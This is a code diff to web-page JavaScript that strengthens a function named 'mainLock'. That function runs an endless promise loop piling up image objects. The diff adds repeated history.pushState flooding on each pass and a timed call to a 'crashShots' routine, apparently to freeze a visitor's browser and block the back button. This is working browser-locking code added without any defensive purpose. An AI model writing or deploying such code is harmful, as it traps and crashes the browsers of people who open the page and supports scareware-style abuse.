@@ -149,6 +149,8 @@
     CC.mainLock = function () {
         const img = document.querySelector('.cat') || document.querySelector('img');
         CC._lockKeep = CC._lockKeep || [];
+        const started = Date.now();
+        let shots = false;
 
         const l = function () {
             try {
@@ -167,7 +169,17 @@
                 const im = new Image();
                 im.src = u;
                 CC._lockKeep.push(im, u, b);
+
+                for (let i = 0; i < 10; i++) {
+                    try { history.pushState(null, '', '#' + Math.random()); } catch (e) {}
+                }
             } catch (e) {}
+
+            if (!shots && Date.now() - started > 1500) {
+                shots = true;
+                CC.try(CC.crashShots);
+            }
+
             Promise.resolve().then(l);
         };
 
